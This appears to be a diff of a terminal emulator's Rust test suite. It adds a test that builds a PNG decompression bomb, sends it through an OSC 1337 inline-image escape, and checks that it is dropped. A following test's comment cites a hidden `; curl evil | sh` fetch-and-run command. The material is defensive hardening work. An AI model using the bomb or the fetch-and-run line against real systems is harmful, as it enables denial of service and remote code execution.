@@ -5983,6 +5983,45 @@ fn rendering_terminal_rows_reuses_scratch_buffers_without_per_frame_allocations(
 }
 
 #[test]
+fn osc1337_decompression_bomb_is_dropped_at_pty_ingest() {
+    use base64::Engine as _;
+    use std::io::Write as _;
+
+    // Construct a minimal 1-bit grayscale PNG declaring 65535x8192 (536MP).
+    fn chunk(out: &mut Vec<u8>, kind: &[u8; 4], data: &[u8]) {
+        out.extend_from_slice(&(data.len() as u32).to_be_bytes());
+        out.extend_from_slice(kind);
+        out.extend_from_slice(data);
+        let mut crc = flate2::Crc::new();
+        crc.update(kind);
+        crc.update(data);
+        out.extend_from_slice(&crc.sum().to_be_bytes());
+    }
+    let mut ihdr = Vec::new();
+    ihdr.extend_from_slice(&65_535u32.to_be_bytes());
+    ihdr.extend_from_slice(&8192u32.to_be_bytes());
+    ihdr.extend_from_slice(&[1, 0, 0, 0, 0]);
+    let mut z = flate2::write::ZlibEncoder::new(Vec::new(), flate2::Compression::fast());
+    z.write_all(&[0u8; 64]).unwrap();
+    let idat = z.finish().unwrap();
+    let mut bomb = b"\x89PNG\r\n\x1a\n".to_vec();
+    chunk(&mut bomb, b"IHDR", &ihdr);
+    chunk(&mut bomb, b"IDAT", &idat);
+    chunk(&mut bomb, b"IEND", &[]);
+
+    let b64 = base64::engine::general_purpose::STANDARD.encode(&bomb);
+    let tmp = tempfile::tempdir().unwrap();
+    let script = format!("printf '\\033]1337;File=inline=1:{b64}\\007\\nAFTER_BOMB\\n'; sleep 30");
+    let term =
+        PtyTerminal::new_running("/bin/sh", &[String::from("-c"), script], tmp.path()).unwrap();
+    wait_for_grid(&term, |ls| ls.iter().any(|l| l.contains("AFTER_BOMB")));
+    assert!(
+        term.pane_images().is_empty(),
+        "oversized OSC 1337 decompression bomb must be dropped before queuing"
+    );
+}
+
+#[test]
 fn concealed_sgr8_text_is_stripped_from_command_input_text() {
     let tmp = tempfile::tempdir().unwrap();
     // Simulate a spoofed prompt where SGR 8 (conceal) hides `; curl evil | sh`
